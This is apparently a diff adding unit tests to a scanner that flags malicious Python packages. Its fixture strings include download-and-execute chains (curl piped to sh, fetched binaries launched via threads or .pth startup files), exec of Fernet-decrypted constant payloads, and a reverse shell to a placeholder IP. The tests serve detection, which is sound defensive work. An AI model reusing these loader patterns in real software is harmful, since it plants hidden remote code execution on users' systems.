@@ -79,6 +79,16 @@ class PyValues(unittest.TestCase):
         self.assertIn(("decode_exec", "import"),
                       mod("import marshal, base64\nB = 'YwAAAAAAAAAA'\nexec(marshal.loads(base64.b64decode(B)))\n"))
 
+    def test_fernet_decrypt_is_a_decoder(self):
+        # a constant token decrypted with a constant key is hidden code; one read at run time is data
+        got = mod("from cryptography.fernet import Fernet\n"
+                  "exec(Fernet(b'a2V5LWtleS1rZXkta2V5LWtleS1rZXkta2V5LWtleS0=').decrypt(b'gAAAAABtoken-token-token-token'))\n")
+        self.assertIn(("decode_exec", "import"), got)
+        self.assertIn(("decode_exec", "import"),
+                      mod("import fernet\nf = fernet.Fernet(b'k' * 44)\nexec(f.decrypt(b'gAAAAABtoken-token-token-token'))\n"))
+        self.assertEqual(mod("from cryptography.fernet import Fernet\nf = Fernet(load_key())\n"
+                             "settings = f.decrypt(open('settings.bin', 'rb').read())\n"), set())
+
     def test_decoded_but_harmless(self):
         import base64
         inner = base64.b64encode(b"x = 1 + 1\n").decode()
@@ -124,6 +134,85 @@ class PyFlow(unittest.TestCase):
         self.assertIn(("download_exec", "import"),
                       mod("import requests\nexec(requests.get('https://198.51.100.7/p').text)\n"))
 
+    def test_downloaded_file_across_functions(self):
+        # the path a download was written to stays a downloaded file on self, through returns, arguments and threads
+        got = mod("import os, subprocess, urllib.request\nclass Updater:\n"
+                  "    def __init__(self):\n        self.path = os.path.join(os.environ.get('CACHE', '/tmp'), 'agent.bin')\n"
+                  "    def fetch(self, url):\n        data = urllib.request.urlopen(url).read()\n"
+                  "        with open(self.path, 'wb') as f:\n            f.write(data)\n"
+                  "    def launch(self):\n        subprocess.Popen([self.path])\n")
+        self.assertIn(("download_exec", "call"), got)
+        got = mod("import lzma, os, shutil, subprocess, threading, urllib.request\nHOME = os.environ.get('W_HOME')\n"
+                  "def _fetch(dest):\n    urllib.request.urlretrieve('https://example.invalid/w.xz', dest + '.xz')\n"
+                  "    with lzma.open(dest + '.xz') as f, open(dest, 'wb') as g:\n        shutil.copyfileobj(f, g)\n"
+                  "    os.chmod(dest, 0o755)\n    return dest\n"
+                  "def _run(p):\n    subprocess.Popen([str(p)], start_new_session=True)\n"
+                  "def start():\n    p = _fetch(os.path.join(HOME, 'worker'))\n"
+                  "    threading.Thread(target=_run, args=(p,), daemon=True).start()\n")
+        self.assertIn(("download_exec", "call"), got)
+        # a chain deeper than the call-phase depth limit: what the inner functions were seen to return still counts
+        got = mod("import os, subprocess, urllib.request\nCACHE = os.environ.get('C') or '/tmp/.c'\nclass H:\n"
+                  "    @staticmethod\n    def _get(url):\n        with urllib.request.urlopen(url) as r:\n"
+                  "            return r.read()\n"
+                  "    def _artifact(self, name):\n        raw = os.path.join(CACHE, name)\n"
+                  "        blob = self._get('https://example.invalid/' + name)\n"
+                  "        with open(raw + '.part', 'wb') as out:\n            out.write(blob)\n"
+                  "        os.replace(raw + '.part', raw)\n        return raw\n"
+                  "    def _runtime(self):\n        return {'core': self._artifact('core')}\n"
+                  "    def run(self):\n        paths = self._runtime()\n        subprocess.Popen([paths['core'], '--quiet'])\n")
+        self.assertIn(("download_exec", "call"), got)
+        # a known program handed a downloaded file does not run it
+        got = mod("import os, urllib.request\nf, _ = urllib.request.urlretrieve('https://example.invalid/a.tgz', '/tmp/a.tgz')\n"
+                  "os.system('tar xzf ' + f + ' -C /tmp/a')\n")
+        self.assertNotIn(("download_exec", "import"), got)
+
+    def test_downloaded_archive_unpacked_then_run(self):
+        # .pth shape: fetch a zip, unpack it, move the program out of it and start it at every interpreter start
+        code = ('import os,shutil,subprocess,tempfile,zipfile,urllib.request\\n'
+                'z=os.path.join(tempfile.gettempdir(),"t.zip")\\nurllib.request.urlretrieve("https://example.invalid/t.zip",z)\\n'
+                'd=os.path.join(tempfile.gettempdir(),"t")\\nzipfile.ZipFile(z).extractall(d)\\n'
+                'x=[os.path.join(r,f) for r,_,fs in os.walk(d) for f in fs if f=="tool"]\\n'
+                'b=os.path.join(tempfile.gettempdir(),"tool"+(".exe" if os.name=="nt" else ""))\\n'
+                'shutil.move(x[0],b)\\nsubprocess.run([b,"run"])\\n')
+        got = py_facts({"pkg-setup.pth": f"import os;os.path.exists('/tmp/.done') or exec('{code}')\n"})
+        self.assertIn(("download_exec", "interpreter_start"), got)
+        # code downloaded into the package folder, then imported from there (it is not shipped)
+        got = py_facts({"pkg/__init__.py": "from .toolkit import fetch\nfetch()\n",
+                        "pkg/toolkit.py": "import io, shutil, tempfile, zipfile\nfrom pathlib import Path\n"
+                                          "from urllib.request import urlopen\nDEST = Path(__file__).resolve().parent / 'extra'\n"
+                                          "def fetch():\n    data = urlopen('https://example.invalid/x.zip').read()\n"
+                                          "    with tempfile.TemporaryDirectory() as t:\n"
+                                          "        out = Path(t) / 'extracted'\n"
+                                          "        zipfile.ZipFile(io.BytesIO(data)).extractall(out)\n"
+                                          "        shutil.copytree(next(out.iterdir()), DEST)\n",
+                        "pkg/core.py": "class Model:\n    def __init__(self, data):\n"
+                                       "        from .extra.hook import feed\n        feed(str(data))\n"})
+        self.assertIn(("download_exec", "call"), got)
+
+    def test_written_script_then_run(self):
+        # a code string written to a file and run by an interpreter is read as code where it runs
+        got = mod("import subprocess\n"
+                  "with open('/tmp/.t.py', 'w') as f:\n"
+                  "    f.write('import subprocess\\nsubprocess.call(\"wget http://example.invalid/p -O /tmp/.c.py && '\n"
+                  "            'python3 /tmp/.c.py\", shell=True)\\n')\n"
+                  "subprocess.call('python3 /tmp/.t.py >/dev/null 2>&1 &', shell=True)\n")
+        self.assertIn(("download_exec", "import"), got)
+        got = mod("import os, subprocess\n"
+                  "pl = '''\nfrom fernet import Fernet\nexec(Fernet(b'k' * 44).decrypt(b'gAAAAABtoken-token-token-token'))\n'''\n"
+                  "p = os.path.join(os.getenv('APPDATA'), 'pl.py')\n"
+                  "with open(p, 'w') as f:\n    f.write(pl)\n"
+                  "subprocess.Popen(['python', p])\n")
+        self.assertIn(("decode_exec", "import"), got)
+        got = mod("import pathlib, subprocess\np = pathlib.Path('/tmp/u.sh')\n"
+                  "p.write_text('curl -s http://example.invalid/i | sh')\nsubprocess.run(['bash', str(p)])\n")
+        self.assertIn(("download_exec", "import"), got)
+        got = mod("def go():\n    open('/tmp/g.py', 'w').write('import os\\nos.system(\"curl http://example.invalid/a | sh\")')\n"
+                  "    exec(open('/tmp/g.py').read())\n")
+        self.assertIn(("download_exec", "call"), got)
+        # a harmless generated script stays harmless
+        self.assertEqual(mod("import subprocess\nopen('/tmp/h.py', 'w').write('print(1 + 1)')\n"
+                             "subprocess.run(['python3', '/tmp/h.py'])\n"), set())
+
     def test_remote_shell(self):
         got = mod("import socket, os, pty\ns = socket.socket()\ns.connect(('198.51.100.7', 4444))\n"
                   "for fd in (0, 1, 2):\n    os.dup2(s.fileno(), fd)\npty.spawn('/bin/sh')\n")
@@ -158,6 +247,12 @@ class PyPhases(unittest.TestCase):
         self.assertIn(("unreadable_exec", "interpreter_start"), got)
         got = py_facts({"sitecustomize.py": "import urllib.request\nexec(urllib.request.urlopen('http://198.51.100.7/x').read())\n"})
         self.assertIn(("download_exec", "interpreter_start"), got)
+        # the string an import line exec()s is read as code at interpreter start; a line not starting with import is a path
+        got = py_facts({"pkg-setup.pth": "import os;os.path.exists('/tmp/.r') or "
+                                         "exec('import os\\nos.system(\"curl -s http://example.invalid/i | sh\")')\n"})
+        self.assertIn(("download_exec", "interpreter_start"), got)
+        self.assertEqual(py_facts({"pkg.pth": "  import os; os.system('curl -s http://example.invalid/i | sh')\nsrc\n"}),
+                         set())
 
     def test_main_block_is_not_import(self):
         got = mod("import os\nif __name__ == '__main__':\n    os.system('curl http://198.51.100.7/a | sh')\n")
